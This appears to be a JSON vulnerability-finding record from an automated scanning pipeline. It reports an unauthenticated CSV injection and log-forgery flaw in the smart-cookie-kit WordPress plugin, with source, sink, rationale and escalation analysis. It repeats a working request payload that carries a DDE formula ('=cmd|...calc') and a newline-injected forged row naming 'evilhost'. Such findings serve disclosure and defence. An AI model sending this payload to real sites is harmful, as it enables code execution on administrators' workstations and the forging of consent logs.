@@ -1,0 +1,60 @@
+{
+  "id": "64d1b8059dc03615",
+  "target": "smart-cookie-kit",
+  "version": "2.3.2",
+  "vuln_class": "csv_injection",
+  "finding": "CSV_INJECTION via fwrite($log_file, \"\n\".implode(',', $content)) -> wp-content/cookie-preferences-log/Cookie_UserSettings_Log_YYYYMM.csv",
+  "status": "Confirmed",
+  "verdict": "confirmed",
+  "confidence": "high",
+  "severity_hint": "medium",
+  "file": "plugin_admin.php",
+  "line": 1209,
+  "code": "$content = array($_REQUEST['ref'], $_REQUEST['first_ref'], date(...), $remote_ip, $_REQUEST['update_type'], $_REQUEST['settings']['technical'], $_REQUEST['settings']['statistics'], $_REQUEST['settings']['profiling']); fwrite($log_file, \"\n\".implode(',', $content));",
+  "source": "$_REQUEST['ref'|'first_ref'|'update_type'|'settings'][...] via wp_ajax_nopriv_nmod_sck_privacy_updated",
+  "sink": "fwrite($log_file, \"\n\".implode(',', $content)) -> wp-content/cookie-preferences-log/Cookie_UserSettings_Log_YYYYMM.csv",
+  "guards": [],
+  "engines": [
+    "engine1",
+    "engine8",
+    "engine3"
+  ],
+  "agreement": true,
+  "rationale": "Unauthenticated CSV Injection + log forgery. save_server_log() is registered on both wp_ajax_ and wp_ajax_nopriv_nmod_sck_privacy_updated (plugin_admin.php:29-30) with NO nonce and NO capability check. Five request fields ($_REQUEST ref/first_ref/update_type and settings[technical|statistics|profiling]) are written verbatim (no escaping, no formula-neutralising prefix, no comma/newline encoding) into a server-side CSV that the admin opens/exports. Confirmed dynamically with a cookie-less POST.",
+  "diff": "",
+  "verification": [
+    {
+      "verdict": "confirmed",
+      "method": "engine3 dynamic + escalation/chain",
+      "evidence": "Cookie-less POST to /wp-admin/admin-ajax.php action=nmod_sck_privacy_updated (no cookie, no nonce) returned HTTP 200 and appended to Cookie_UserSettings_Log_202608.csv: row began with the raw formula/DDE payload =cmd|'/c calc'!A1 in the Ref column, and +2+3 / =1+1 / @RTPROF in other columns (all CSV formula-trigger prefixes landed unescaped); settings[statistics] value 'X%0aFORGED_ROW_RT,9.9.9.9,evilhost' decoded its %0a to a real newline, injecting a fully attacker-controlled forged CSV row. Verified via cat -A on the file inside the container.",
+      "escalation_attempted": "Chained per §I: traced the CSV write forward to its read/use. (1) The target file is a fixed date-named .csv under wp-content/cookie-preferences-log/, never PHP-included/executed, so NO server-side RCE. (2) Formula/DDE injection escalates to code execution on the workstation of whoever opens or exports the log (the site admin) — =cmd|... / =HYPERLINK / +/@/= prefixes all landed raw. (3) Newline (%0a) injection forges arbitrary log rows: attacker can spoof other visitors' IPs/consent, frame arbitrary IPs, and destroy log integrity/non-repudiation. (4) Unauthenticated unbounded append is also a disk-fill DoS. Path and extension are NOT attacker-controlled (name is date-derived, ext fixed .csv), so it cannot pivot to writing an executable file — no escalation to a webshell. Net: stays a CSV-Injection/log-forgery class defect; no server-side privilege gain, so CVSS is not raised beyond the class baseline.",
+      "payload": "action=nmod_sck_privacy_updated&ref==cmd|'/c calc'!A1&settings[statistics]=X%0aFORGED_ROW_RT,9.9.9.9,evilhost"
+    }
+  ],
+  "dynamic": {
+    "verdict": "confirmed",
+    "method": "engine3 dynamic + escalation/chain",
+    "evidence": "Cookie-less POST to /wp-admin/admin-ajax.php action=nmod_sck_privacy_updated (no cookie, no nonce) returned HTTP 200 and appended to Cookie_UserSettings_Log_202608.csv: row began with the raw formula/DDE payload =cmd|'/c calc'!A1 in the Ref column, and +2+3 / =1+1 / @RTPROF in other columns (all CSV formula-trigger prefixes landed unescaped); settings[statistics] value 'X%0aFORGED_ROW_RT,9.9.9.9,evilhost' decoded its %0a to a real newline, injecting a fully attacker-controlled forged CSV row. Verified via cat -A on the file inside the container.",
+    "escalation_attempted": "Chained per §I: traced the CSV write forward to its read/use. (1) The target file is a fixed date-named .csv under wp-content/cookie-preferences-log/, never PHP-included/executed, so NO server-side RCE. (2) Formula/DDE injection escalates to code execution on the workstation of whoever opens or exports the log (the site admin) — =cmd|... / =HYPERLINK / +/@/= prefixes all landed raw. (3) Newline (%0a) injection forges arbitrary log rows: attacker can spoof other visitors' IPs/consent, frame arbitrary IPs, and destroy log integrity/non-repudiation. (4) Unauthenticated unbounded append is also a disk-fill DoS. Path and extension are NOT attacker-controlled (name is date-derived, ext fixed .csv), so it cannot pivot to writing an executable file — no escalation to a webshell. Net: stays a CSV-Injection/log-forgery class defect; no server-side privilege gain, so CVSS is not raised beyond the class baseline.",
+    "payload": "action=nmod_sck_privacy_updated&ref==cmd|'/c calc'!A1&settings[statistics]=X%0aFORGED_ROW_RT,9.9.9.9,evilhost"
+  },
+  "patch": "",
+  "rule_id": "manual-engine1",
+  "wordpress": "",
+  "php": "",
+  "docker_image": "",
+  "plugin_sha256": "",
+  "os": "",
+  "first_seen": "2026-08-20T05:51:36.836296+00:00",
+  "updated_at": "2026-08-20T05:51:36.854521+00:00",
+  "attempts": 2,
+  "history": [
+    {
+      "at": "2026-08-20T05:51:36.854533+00:00",
+      "engine": "dynamic",
+      "verdict": "confirmed",
+      "evidence": "Cookie-less POST to /wp-admin/admin-ajax.php action=nmod_sck_privacy_updated (no cookie, no nonce) returned HTTP 200 and appended to Cookie_UserSettings_Log_202608.csv: row began with the raw formula/DDE payload =cmd|'/c calc'!A1 in the Ref column, and +2+3 / =1+1 / @RTPROF in other columns (all CSV formula-trigger prefixes landed unescaped); settings[statistics] value 'X%0aFORGED_ROW_RT,9.9.9.9,evilhost' decoded its %0a to a real newline, injecting a fully attacker-controlled forged CSV row. Verified via cat -A on the file inside the container."
+    }
+  ],
+  "dynamic_verdict": "confirmed"
+}
